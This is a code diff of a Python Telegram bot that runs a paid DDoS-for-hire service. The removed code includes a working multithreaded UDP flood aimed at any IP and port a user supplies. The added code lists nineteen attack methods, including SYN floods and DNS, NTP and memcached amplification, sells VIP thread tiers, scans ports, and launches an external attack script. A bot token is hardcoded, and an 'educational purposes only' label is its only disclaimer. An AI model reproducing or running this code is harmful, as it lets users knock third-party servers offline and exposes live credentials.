@@ -1,360 +1,306 @@
-import asyncio
-import socket
-import random
-import time
+# start.py
+import subprocess
 import threading
+import socket
 from telegram import Update
 from telegram.ext import Application, CommandHandler, ContextTypes
+import asyncio
+import time
 import logging
 
 # Configure logging
 logging.basicConfig(level=logging.INFO)
 logger = logging.getLogger(__name__)
 
-class DDoSVIPBot:
-    def __init__(self, token):
-        self.token = token
-        self.attacks = {}
-        self.running_attacks = {}
+# Configuration
+BOT_TOKEN = "8458872310:AAFLv38vIePwGrl8ccSGK-eDX2FS2Jcmj4E"
+ADMIN_ID = 7596961638
+VIP_USERS = {}
+MAX_THREADS_NORMAL = 5
+MAX_THREADS_VIP = 30
+MAX_RECONNECT_ATTEMPTS = 5
+
+METHODS = {
+    "MCBOT": "Minecraft Bot Attack",
+    "FIVEM": "FiveM Server Attack", 
+    "CPS": "Connections Per Second",
+    "VSE": "Valve Source Engine",
+    "NTP": "NTP Amplification",
+    "CHAR": "Character Generator",
+    "UDP": "UDP Flood",
+    "SYN": "SYN Flood",
+    "DNS": "DNS Amplification",
+    "TS3": "TeamSpeak3 Attack",
+    "CONNECTION": "Connection Flood",
+    "MCPE": "Minecraft PE Attack",
+    "RDP": "RDP Attack",
+    "MEM": "Memcached Attack",
+    "ICMP": "ICMP Flood",
+    "ARD": "Apple Remote Desktop",
+    "TCP": "TCP Flood",
+    "CLDAP": "CLDAP Reflection",
+    "MINECRAFT": "Minecraft Protocol"
+}
+
+class DDoSBot:
+    def __init__(self):
+        self.app = None
+        self.reconnect_attempts = 0
+        self.is_running = False
         
+    def initialize_bot(self):
+        """Initialize bot with handlers"""
+        try:
+            self.app = Application.builder().token(BOT_TOKEN).build()
+            self.setup_handlers()
+            logger.info("Bot initialized successfully")
+            return True
+        except Exception as e:
+            logger.error(f"Failed to initialize bot: {e}")
+            return False
+
+    def setup_handlers(self):
+        """Setup command handlers"""
+        self.app.add_handler(CommandHandler("start", self.start))
+        self.app.add_handler(CommandHandler("infoweb", self.info_web))
+        self.app.add_handler(CommandHandler("methods", self.show_methods))
+        self.app.add_handler(CommandHandler("vip", self.vip))
+        
+        for method in METHODS.keys():
+            self.app.add_handler(CommandHandler(method, self.attack))
+
     async def start(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
         """Handle /start command"""
-        user = update.effective_user
-        welcome_text = f"""
-╔══════════════════════════════════════╗
-║           🚀 VIP DDOS BOT           ║
-║           Ultimate Power            ║
-╚══════════════════════════════════════╝
+        user_id = update.effective_user.id
+        is_vip = self.is_vip(user_id)
+        
+        welcome_msg = f"""
+DDoS Bot - Layer 4
 
-👋 Welcome {user.first_name}!
+Welcome to the security testing tool!
 
-🎯 Exclusive UDP Hex Method
-⚡ High Performance Engine
-🔥 10 Threads Auto-Scaling
+Available Commands:
+/start - Show bot information
+/infoweb <url> - Scan website information
+/methods - Show attack methods
+/vip <id> <days> - Grant VIP (Admin only)
 
-📋 Available Commands:
-├── /attack <ip> <port> <time> <size>
-├── /methods - Technical details  
-├── /status - Active operations
-└── /stop - Emergency shutdown
+Attack Methods: /TCP, /UDP, /SYN, /MINECRAFT, etc.
 
-💡 Example:
-/attack 1.1.1.1 80 60 1024
+VIP Status: {is_vip}
+Max Threads: {MAX_THREADS_VIP if is_vip else MAX_THREADS_NORMAL}
 
-🔒 Secure | Fast | Powerful
+For educational purposes only.
         """
-        await update.message.reply_text(welcome_text)
+        await update.message.reply_text(welcome_msg)
 
-    async def methods(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
+    async def info_web(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
+        """Handle /infoweb command"""
+        if len(context.args) < 1:
+            await update.message.reply_text("Usage: /infoweb <url>")
+            return
+            
+        url = context.args[0]
+        if not url.startswith(('http://', 'https://')):
+            url = 'http://' + url
+            
+        try:
+            domain = url.split('//')[-1].split('/')[0]
+            ip = socket.gethostbyname(domain)
+            
+            minecraft_ports = [25565, 25566, 25567, 25568, 25569, 25570]
+            open_ports = []
+            
+            for port in minecraft_ports:
+                try:
+                    with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as sock:
+                        sock.settimeout(2)
+                        result = sock.connect_ex((ip, port))
+                        if result == 0:
+                            open_ports.append(port)
+                except:
+                    continue
+                
+            response = f"""
+Website Information: {url}
+
+IP Address: {ip}
+Open Minecraft Ports: {', '.join(map(str, open_ports)) if open_ports else 'None'}
+
+Scanned Ports: 25565, 25566, 25567, 25568, 25569, 25570
+            """
+            await update.message.reply_text(response)
+            
+        except Exception as e:
+            await update.message.reply_text(f"Error: {str(e)}")
+
+    async def show_methods(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
         """Handle /methods command"""
-        methods_text = """
-╔══════════════════════════════════════╗
-║           🔥 VIP UDP METHOD          ║
-╚══════════════════════════════════════╝
-
-⚡ HEX FLOOD TECHNOLOGY
-├── Protocol: UDP
-├── Threads: 10 (Auto)
-├── Payload: Hex + Random
-└── Max Time: 3600s
-
-🎯 PERFORMANCE FEATURES
-├── Burst Packet Sending
-├── Bandwidth Optimization  
-├── Connection Bypass
-└── Real-time Monitoring
-
-📊 TECHNICAL SPECS
-├── Min Size: 10 bytes
-├── Max Size: 65500 bytes
-├── Default Threads: 10
-└── Max Duration: 1 hour
-
-🚀 USAGE:
-/attack <IP> <PORT> <TIME> <SIZE>
-
-💡 EXAMPLE:
-/attack 192.168.1.1 80 120 512
-        """
+        methods_text = "Available Attack Methods:\n\n"
+        for method, description in METHODS.items():
+            methods_text += f"/{method} - {description}\n"
+            
+        methods_text += f"\nUsage: /METHOD IP:PORT THREADS DURATION"
+        methods_text += f"\nVIP: {MAX_THREADS_VIP} threads | Normal: {MAX_THREADS_NORMAL} threads"
+        
         await update.message.reply_text(methods_text)
 
-    def udp_hex_attack(self, ip, port, duration, packet_size, attack_id, user_id):
-        """VIP UDP Hex Attack - Premium Performance"""
-        start_time = time.time()
-        end_time = start_time + duration
-        packet_count = 0
-        thread_count = 10  # Premium 10 threads
+    async def vip(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
+        """Handle /vip command"""
+        user_id = update.effective_user.id
         
-        # Store attack info
-        self.running_attacks[attack_id] = {
-            'user_id': user_id,
-            'method': 'UDP HEX',
-            'target': f"{ip}:{port}",
-            'start_time': start_time,
-            'packets_sent': 0,
-            'status': 'running'
-        }
-        
-        def udp_hex_thread(thread_id):
-            local_count = 0
-            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-            sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        if user_id != ADMIN_ID:
+            await update.message.reply_text("Only Admin can grant VIP!")
+            return
             
-            while time.time() < end_time and self.running_attacks[attack_id]['status'] == 'running':
-                try:
-                    # Premium Hex payload - Optimized for performance
-                    hex_prefix = bytes.fromhex("DEADBEEF")
-                    random_data = random.randbytes(packet_size - 4)
-                    payload = hex_prefix + random_data
-                    
-                    # High-performance burst sending
-                    for _ in range(20):  # Enhanced burst rate
-                        sock.sendto(payload, (ip, port))
-                        local_count += 1
-                        
-                    # Optimized counter update
-                    if local_count % 150 == 0:
-                        self.running_attacks[attack_id]['packets_sent'] += local_count
-                        local_count = 0
-                        
-                except Exception as e:
-                    continue
+        if len(context.args) < 2:
+            await update.message.reply_text("Usage: /vip <user_id> <days>")
+            return
             
-            sock.close()
-            self.running_attacks[attack_id]['packets_sent'] += local_count
-        
-        # Launch premium attack threads
-        threads = []
-        for i in range(thread_count):
-            thread = threading.Thread(target=udp_hex_thread, args=(i,))
-            thread.daemon = True
-            thread.start()
-            threads.append(thread)
-        
-        # Monitor attack completion
-        for thread in threads:
-            thread.join()
-        
-        self.running_attacks[attack_id]['status'] = 'completed'
-        return self.running_attacks[attack_id]['packets_sent']
+        try:
+            target_id = int(context.args[0])
+            days = int(context.args[1])
+            expiry = time.time() + (days * 86400)
+            
+            VIP_USERS[target_id] = expiry
+            await update.message.reply_text(f"VIP granted for user {target_id} for {days} days!")
+        except ValueError:
+            await update.message.reply_text("Invalid user_id or days")
 
     async def attack(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
-        """Handle /attack command"""
-        user = update.effective_user
-        user_id = user.id
+        """Handle attack commands"""
+        user_id = update.effective_user.id
+        method = update.message.text.split(' ')[0][1:].upper()
         
-        # Check parameters
-        if len(context.args) != 4:
+        is_vip = self.is_vip(user_id)
+        max_threads = MAX_THREADS_VIP if is_vip else MAX_THREADS_NORMAL
+        
+        if len(context.args) < 3:
             await update.message.reply_text(
-                "❌ Invalid Command Format\n\n"
-                "📋 Usage: /attack <ip> <port> <time> <size>\n"
-                "💡 Example: /attack 1.1.1.1 80 60 1024\n\n"
-                "🔧 IP: Target address\n"
-                "🎯 Port: Service port\n"
-                "⏱️ Time: Duration in seconds\n"
-                "📦 Size: Packet size in bytes"
+                f"Usage: /{method} IP:PORT THREADS DURATION\n\n"
+                f"VIP: {MAX_THREADS_VIP} threads | Normal: {MAX_THREADS_NORMAL} threads\n"
+                f"Your VIP Status: {is_vip}"
             )
             return
-        
-        ip, port_str, time_str, size_str = context.args
-        
-        # Validate parameters
+            
         try:
-            port = int(port_str)
-            duration = int(time_str)
-            packet_size = int(size_str)
-                
-            if duration > 3600:
-                await update.message.reply_text("⏰ Time limit: Maximum 3600 seconds")
+            target = context.args[0]
+            threads = int(context.args[1])
+            duration = int(context.args[2])
+            
+            if ':' not in target:
+                await update.message.reply_text("Target format must be IP:PORT")
                 return
                 
-            if packet_size > 65500:
-                await update.message.reply_text("📦 Size limit: Maximum 65500 bytes")
-                return
-                
-            if packet_size < 10:
-                await update.message.reply_text("📦 Minimum packet size: 10 bytes")
+            ip, port = target.split(':')
+            port = int(port)
+            
+            if threads > max_threads:
+                await update.message.reply_text(
+                    f"Thread limit exceeded! Maximum: {max_threads} threads\n"
+                    f"Your VIP Status: {is_vip}"
+                )
                 return
                 
         except ValueError:
-            await update.message.reply_text("🔢 Invalid parameters: Port, time, and size must be numbers")
+            await update.message.reply_text("Invalid threads or duration")
             return
-        
-        # Generate unique attack ID
-        attack_id = f"VIP_{user_id}_{int(time.time())}"
-        
-        # Send attack initiation message
-        init_message = await update.message.reply_text(
-            f"🚀 INITIATING VIP ATTACK\n\n"
-            f"╔══════════════════════════════╗\n"
-            f"║ 🎯 TARGET: {ip}:{port}\n"
-            f"║ ⏱️ DURATION: {duration}s\n"
-            f"║ 📦 PACKET SIZE: {packet_size} bytes\n"
-            f"║ 🔥 THREADS: 10\n"
-            f"║ ⚡ METHOD: UDP HEX\n"
-            f"╚══════════════════════════════╝\n\n"
-            f"🆔 Operation: {attack_id}\n"
-            f"📡 Status: Launching..."
-        )
-        
-        # Execute attack in background
-        asyncio.create_task(
-            self.execute_attack(update, context, ip, port, duration, packet_size, attack_id, init_message.message_id)
-        )
+        except Exception as e:
+            await update.message.reply_text(f"Error: {str(e)}")
+            return
 
-    async def execute_attack(self, update: Update, context: ContextTypes.DEFAULT_TYPE, ip, port, duration, packet_size, attack_id, message_id):
-        """Execute the attack and update progress"""
-        user = update.effective_user
+        status_msg = await update.message.reply_text("Starting attack...")
         
         try:
-            # Update to active status
-            await context.bot.edit_message_text(
-                chat_id=update.effective_chat.id,
-                message_id=message_id,
-                text=
-                f"⚡ VIP ATTACK ACTIVE\n\n"
-                f"╔══════════════════════════════╗\n"
-                f"║ 🎯 TARGET: {ip}:{port}\n"
-                f"║ ⏱️ DURATION: {duration}s\n"
-                f"║ 📦 PACKET SIZE: {packet_size} bytes\n"
-                f"║ 🔥 THREADS: 10\n"
-                f"║ ⚡ METHOD: UDP HEX\n"
-                f"╚══════════════════════════════╝\n\n"
-                f"🆔 Operation: {attack_id}\n"
-                f"📊 Status: ATTACKING...\n"
-                f"🔥 Packets flowing..."
-            )
+            cmd = ['python', 'START.PY', method, ip, str(port), str(threads), str(duration)]
             
-            # Execute premium attack
-            total_packets = self.udp_hex_attack(ip, port, duration, packet_size, attack_id, user.id)
-            
-            # Calculate performance metrics
-            total_bytes = total_packets * packet_size
-            bandwidth_mbps = (total_bytes * 8) / (duration * 1000000)
-            packets_per_second = total_packets / duration
-            
-            # Send completion report
-            await context.bot.edit_message_text(
-                chat_id=update.effective_chat.id,
-                message_id=message_id,
-                text=
-                f"✅ VIP ATTACK COMPLETED\n\n"
-                f"╔══════════════════════════════╗\n"
-                f"║ 🎯 TARGET: {ip}:{port}\n"
-                f"║ ⏱️ DURATION: {duration}s\n"
-                f"║ 📦 PACKET SIZE: {packet_size} bytes\n"
-                f"║ 🔥 THREADS: 10\n"
-                f"║ ⚡ METHOD: UDP HEX\n"
-                f"╚══════════════════════════════╝\n\n"
-                f"📊 PERFORMANCE REPORT\n"
-                f"├── Packets Sent: {total_packets:,}\n"
-                f"├── Data Transferred: {total_bytes / (1024*1024):.2f} MB\n"
-                f"├── Bandwidth: {bandwidth_mbps:.2f} Mbps\n"
-                f"└── Speed: {packets_per_second:.0f} pps\n\n"
-                f"🎯 Status: MISSION ACCOMPLISHED"
-            )
-            
-            # Clean up operation
-            if attack_id in self.running_attacks:
-                del self.running_attacks[attack_id]
+            def run_attack():
+                try:
+                    subprocess.run(cmd, timeout=duration + 10, check=True)
+                except subprocess.TimeoutExpired:
+                    logger.warning("Attack process timeout")
+                except subprocess.CalledProcessError as e:
+                    logger.error(f"Attack process failed: {e}")
+                except Exception as e:
+                    logger.error(f"Unexpected error in attack: {e}")
                 
-        except Exception as e:
-            logger.error(f"Attack error: {e}")
-            await context.bot.edit_message_text(
-                chat_id=update.effective_chat.id,
-                message_id=message_id,
-                text=
-                f"❌ ATTACK TERMINATED\n\n"
-                f"🆔 Operation: {attack_id}\n"
-                f"📛 Status: FAILED\n"
-                f"🔧 Error: {str(e)}\n\n"
-                f"⚠️ Please check parameters and try again"
-            )
-
-    async def status(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
-        """Handle /status command"""
-        user_id = update.effective_user.id
-        
-        # Find user's active operations
-        user_attacks = []
-        for attack_id, attack_info in self.running_attacks.items():
-            if attack_info['user_id'] == user_id and attack_info['status'] == 'running':
-                user_attacks.append(attack_info)
-        
-        if not user_attacks:
-            await update.message.reply_text(
-                "📊 SYSTEM STATUS\n\n"
-                "✅ No active operations\n"
-                "🟢 System ready for commands\n\n"
-                "💡 Use /attack to launch new operation"
-            )
-            return
-        
-        status_text = "📊 ACTIVE OPERATIONS\n\n"
-        for attack in user_attacks:
-            elapsed = time.time() - attack['start_time']
-            bandwidth = (attack['packets_sent'] * 1024 * 8) / (elapsed * 1000000) if elapsed > 0 else 0
-            packets_per_second = attack['packets_sent'] / elapsed if elapsed > 0 else 0
+            thread = threading.Thread(target=run_attack)
+            thread.daemon = True
+            thread.start()
             
-            status_text += (
-                f"╔══════════════════════════════╗\n"
-                f"║ 🎯 {attack['method']}\n"
-                f"║ 📍 {attack['target']}\n"
-                f"║ ⏱️ {elapsed:.1f}s elapsed\n"
-                f"║ 📦 {attack['packets_sent']:,} packets\n"
-                f"║ ⚡ {bandwidth:.2f} Mbps\n"
-                f"║ 🔥 {packets_per_second:.0f} pps\n"
-                f"║ 🟢 STATUS: ACTIVE\n"
-                f"╚══════════════════════════════╝\n\n"
-            )
-        
-        await update.message.reply_text(status_text)
+            success_msg = f"""
+Attack Started Successfully
 
-    async def stop(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
-        """Handle /stop command"""
-        user_id = update.effective_user.id
-        
-        stopped_count = 0
-        for attack_id, attack_info in self.running_attacks.items():
-            if attack_info['user_id'] == user_id and attack_info['status'] == 'running':
-                attack_info['status'] = 'stopped'
-                stopped_count += 1
-        
-        if stopped_count > 0:
-            await update.message.reply_text(
-                f"🛑 EMERGENCY STOP\n\n"
-                f"✅ Terminated {stopped_count} operations\n"
-                f"🔒 All attacks stopped\n"
-                f"🟢 System safe"
-            )
-        else:
-            await update.message.reply_text(
-                "ℹ️ SYSTEM INFO\n\n"
-                "No active operations found\n"
-                "System is currently idle"
-            )
+Method: {method}
+Target: {ip}:{port}
+Threads: {threads}
+Duration: {duration}s
+VIP Status: {is_vip}
 
-    def run(self):
-        """Start the premium bot"""
-        application = Application.builder().token(self.token).build()
-        
-        # Add premium command handlers
-        application.add_handler(CommandHandler("start", self.start))
-        application.add_handler(CommandHandler("methods", self.methods))
-        application.add_handler(CommandHandler("attack", self.attack))
-        application.add_handler(CommandHandler("status", self.status))
-        application.add_handler(CommandHandler("stop", self.stop))
-        
-        # Launch premium service
-        print("🚀 VIP DDoS Bot - Premium Service Activated")
-        print("🔒 Secure | ⚡ Fast | 🔥 Powerful")
-        application.run_polling()
+Running...
+            """
+            await status_msg.edit_text(success_msg)
+            
+            await asyncio.sleep(duration + 2)
+            await update.message.reply_text(f"Attack {method} completed!")
+            
+        except Exception as e:
+            await status_msg.edit_text(f"Failed to start attack: {str(e)}")
 
-# Premium Service Activation
+    def is_vip(self, user_id):
+        """Check if user has VIP status"""
+        if user_id in VIP_USERS:
+            if time.time() < VIP_USERS[user_id]:
+                return True
+            else:
+                del VIP_USERS[user_id]
+        return False
+
+    async def handle_error(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
+        """Handle errors"""
+        logger.error(f"Exception while handling update: {context.error}")
+
+    def run_with_reconnect(self):
+        """Run bot with reconnection logic"""
+        self.is_running = True
+        
+        while self.is_running and self.reconnect_attempts < MAX_RECONNECT_ATTEMPTS:
+            try:
+                if self.initialize_bot():
+                    self.app.add_error_handler(self.handle_error)
+                    logger.info("Starting bot polling...")
+                    self.app.run_polling()
+                    break
+                else:
+                    raise Exception("Failed to initialize bot")
+                    
+            except Exception as e:
+                self.reconnect_attempts += 1
+                logger.error(f"Bot crashed (attempt {self.reconnect_attempts}/{MAX_RECONNECT_ATTEMPTS}): {e}")
+                
+                if self.reconnect_attempts < MAX_RECONNECT_ATTEMPTS:
+                    logger.info(f"Reconnecting in 10 seconds...")
+                    time.sleep(10)
+                else:
+                    logger.error("Max reconnection attempts reached. Stopping bot.")
+                    self.is_running = False
+                    break
+
+    def stop(self):
+        """Stop the bot"""
+        self.is_running = False
+        if self.app:
+            self.app.stop()
+        logger.info("Bot stopped")
+
 if __name__ == "__main__":
-    # Your premium bot token
-    BOT_TOKEN = "8458872310:AAFLv38vIePwGrl8ccSGK-eDX2FS2Jcmj4E"
+    bot = DDoSBot()
     
-    # Initialize premium bot
-    bot = DDoSVIPBot(BOT_TOKEN)
-    bot.run()
+    try:
+        bot.run_with_reconnect()
+    except KeyboardInterrupt:
+        logger.info("Received interrupt signal")
+    except Exception as e:
+        logger.error(f"Fatal error: {e}")
+    finally:
+        bot.stop()
